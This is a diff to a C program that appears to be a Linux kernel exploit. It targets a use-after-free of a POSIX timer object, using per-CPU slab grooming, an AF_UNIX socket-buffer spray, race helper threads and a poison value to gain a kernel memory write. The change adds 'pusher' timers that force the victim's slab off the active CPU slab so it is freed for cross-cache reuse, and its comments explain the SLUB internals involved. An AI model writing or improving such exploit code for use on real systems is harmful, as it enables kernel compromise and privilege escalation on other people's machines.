@@ -543,6 +543,57 @@ static void refill_free_on_cpu5(int n)
         pthread_join(th, NULL);
 }
 
+/* ------------------------------------------------------------------------
+ * Pushers: 29 timers allocated *after* the victim, from the same CPU.
+ *
+ * SLUB only discards an empty slab through __slab_free()'s
+ * "!new.inuse && nr_partial >= min_partial" branch.  A slab that becomes empty
+ * while it is still the CPU's *active* slab never takes that branch: it is
+ * deactivated and parked (frozen) on c->partial instead, where nothing will
+ * evaluate it again (cpu_partial for this size class is 13 objects).
+ *
+ * Allocating 29 objects after the victim fills the victim's slab and forces
+ * ___slab_alloc() -> deactivate_slab() on it, moving the active slab elsewhere.
+ * From then on every free that empties it goes through the discard path.
+ * ---------------------------------------------------------------------- */
+static timer_t g_push[64];
+static int g_push_n;
+
+static void *push_thread(void *arg)
+{
+    struct sigevent ev;
+    int n = (int)(long)arg;
+    int i;
+
+    pin_cpu(5);
+    memset(&ev, 0, sizeof(ev));
+    ev.sigev_notify = SIGEV_NONE;
+    for (i = 0; i < n; i++)
+        if (timer_create(CLOCK_MONOTONIC, &ev, &g_push[i]) != 0)
+            break;
+    g_push_n = i;
+    return NULL;
+}
+
+static int push_timers(int n)
+{
+    pthread_t th;
+    if (n > 64)
+        n = 64;
+    g_push_n = 0;
+    if (pthread_create(&th, NULL, push_thread, (void *)(long)n) != 0)
+        return 0;
+    pthread_join(th, NULL);
+    return g_push_n;
+}
+
+static void free_pushers(void)
+{
+    for (int i = 0; i < g_push_n; i++)
+        timer_delete(g_push[i]);
+    g_push_n = 0;
+}
+
 static void churn_timers(int n)
 {
     struct sigevent ev;
@@ -754,6 +805,7 @@ struct round_cfg {
     int skb_socks;     /* AF_UNIX socketpairs per stage */
     int skb_per;       /* datagrams per socket */
     int skb_only;      /* skip the (ineffective) anon-page spray */
+    int pushers;       /* timers allocated after the victim to fill its slab */
 };
 
 /* returns 1 = write performed, 0 = trigger missed (retryable), -1 = fatal */
@@ -825,6 +877,10 @@ static int run_round(const struct round_cfg *cfg, int idx)
         if (idx == 0)
             logf_("round%d: %d VMAs fragmented, etid=%d, helpers up\n", idx, nvma,
                   g_etid);
+        /* the victim k_itimer is armed: fill its slab and push the active slab
+         * away from it (see push_thread) */
+        if (cfg->pushers)
+            logf_("round%d: %d pushers\n", idx, push_timers(cfg->pushers));
     }
 
     g_killer_run = 1;
@@ -903,6 +959,7 @@ static int run_round(const struct round_cfg *cfg, int idx)
     pin_cpu(5);
 
     free_prefill();
+    free_pushers();
     if (g_verbose)
         dump_slab("after-drain");
 
@@ -979,6 +1036,7 @@ int main(int argc, char **argv)
     cfg.skb_socks = 8;
     cfg.skb_per = 40;
     cfg.skb_only = 0;
+    cfg.pushers = 29;
 
     if (argc > 1 && strcmp(argv[1], "--execed") == 0)
         _exit(0);
@@ -1012,6 +1070,8 @@ int main(int argc, char **argv)
             cfg.skb_per = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--skb-only"))
             cfg.skb_only = 1;
+        else if (!strcmp(argv[i], "--pushers") && i + 1 < argc)
+            cfg.pushers = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--poison"))
             g_poison = 0xdead000000001000ULL;
         else if (!strcmp(argv[i], "--gdelay") && i + 1 < argc)
